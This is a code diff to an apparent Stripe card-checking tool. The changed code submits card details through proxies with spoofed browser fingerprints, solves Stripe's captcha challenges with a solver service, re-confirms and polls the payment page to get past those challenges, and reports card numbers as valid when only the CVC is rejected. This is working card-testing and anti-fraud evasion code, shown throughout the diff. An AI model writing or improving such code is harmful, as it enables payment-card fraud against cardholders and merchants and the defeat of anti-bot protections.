@@ -59,7 +59,10 @@ def _passive_nonecap_enabled() -> bool:
 
 
 def _nonecap_page_url(cs_id: str) -> str:
-    return os.getenv("STRIPE_CHECKOUT_CAPTCHA_URL", "").strip() or "https://js.stripe.com"
+    override = os.getenv("STRIPE_CHECKOUT_CAPTCHA_URL", "").strip()
+    if override:
+        return override
+    return _checkout_page_url(cs_id)
 
 
 def _confirm_lock(checkout_session_id: str) -> asyncio.Lock:
@@ -293,6 +296,32 @@ async def _fingerprint(
         if key not in fp_body:
             raise ValueError(f"Stripe fingerprint failed: {res.text[:200]}")
     return fp_body["guid"], fp_body["muid"], fp_body["sid"]
+
+
+async def _retrieve_payment_page(
+    cs_id: str,
+    pk: str,
+    proxy_session: str | None,
+    *,
+    user_agent: str | None = None,
+) -> dict[str, Any]:
+    """GET payment_pages session — browser polls this after verify_challenge."""
+    from urllib.parse import urlencode
+
+    qs = urlencode({"key": pk, "_stripe_version": _api_version()})
+    url = f"https://api.stripe.com/v1/payment_pages/{cs_id}?{qs}"
+    res = await http.get(
+        url,
+        headers=_stripe_js_headers(user_agent),
+        session=proxy_session,
+    )
+    raise_for_stripe_response(res, "Checkout payment_page")
+    body = res.json()
+    if not isinstance(body, dict):
+        raise ValueError(f"payment_pages GET failed: {res.text[:300]}")
+    if body.get("error"):
+        raise ValueError(f"payment_pages GET: {_stripe_api_error(body, res.text[:300])}")
+    return body
 
 
 async def _init_session(
@@ -625,7 +654,7 @@ async def check_card_checkout(
             raise ValueError("Checkout confirm response missing payment_intent")
 
         outcome, message = resolve_payment_intent_outcome(pi)
-        captcha_token_used: str | None = None
+        verified_challenge = False
         if outcome == "challenge" and nonecap.solve_enabled():
             ch_sitekey, ch_rqdata, _ = _intent_challenge_context(pi)
             sitekey, init_rqdata = extract_passive_captcha(init_body)
@@ -641,7 +670,7 @@ async def check_card_checkout(
                 )
                 token = solve.get("token")
                 if isinstance(token, str) and token.strip():
-                    captcha_token_used = token.strip()
+                    challenge_token = token.strip()
                     if isinstance(solve.get("user_agent"), str):
                         stripe_ua = solve["user_agent"]
                     ekey = solve.get("ekey")
@@ -650,16 +679,38 @@ async def check_card_checkout(
                         pi = await _verify_pi_challenge(
                             pi,
                             pk=pk,
-                            captcha_token=captcha_token_used,
+                            captcha_token=challenge_token,
                             captcha_ekey=ekey_s,
                             proxy_session=proxy_session,
                             user_agent=stripe_ua,
                         )
+                        verified_challenge = True
                         outcome, message = resolve_payment_intent_outcome(pi)
                     except ValueError as exc:
                         message = str(exc)
+            else:
+                message = (
+                    "Checkout challenge missing site_key in PaymentIntent "
+                    "(NoneCap could not run)."
+                )
 
-        if outcome == "challenge" and captcha_token_used:
+        if verified_challenge and outcome == "challenge":
+            try:
+                page_body = await _retrieve_payment_page(
+                    cs_id,
+                    pk,
+                    proxy_session,
+                    user_agent=stripe_ua,
+                )
+                pi_polled = _extract_payment_intent(page_body)
+                if pi_polled is not None:
+                    pi = pi_polled
+                    outcome, message = resolve_payment_intent_outcome(pi)
+            except ValueError:
+                pass
+
+        if outcome == "challenge" and verified_challenge:
+            # Re-confirm after verify (browser flow); passive token is P0 from init, not P1 challenge.
             confirm_pdata = _encode_form(
                 _confirm_fields(
                     pk=pk,
@@ -675,7 +726,7 @@ async def check_card_checkout(
                     month=month,
                     year=year,
                     cvc=cvc,
-                    passive_captcha_token=captcha_token_used,
+                    passive_captcha_token=passive_token,
                 )
             )
             confirm_res = await http.post(
@@ -687,6 +738,20 @@ async def check_card_checkout(
             raise_for_stripe_response(confirm_res, "Checkout confirm (after captcha)")
             confirm_body = confirm_res.json()
             if isinstance(confirm_body, dict):
+                if confirm_body.get("error"):
+                    err = confirm_body["error"]
+                    if isinstance(err, dict) and err.get("code") in {"incorrect_cvc", "invalid_cvc"}:
+                        proxy_ip = await _proxy_exit_ip(session) if http.proxy_enabled() else None
+                        return _ccn_result(
+                            message=str(err.get("message") or err.get("code")),
+                            brand=None,
+                            country=None,
+                            client_ip=None,
+                            proxy_ip=proxy_ip,
+                            cvc_check=None,
+                            amount=display_amount,
+                            started=started,
+                        )
                 pi2 = _extract_payment_intent(confirm_body)
                 if pi2 is not None:
                     pi = pi2
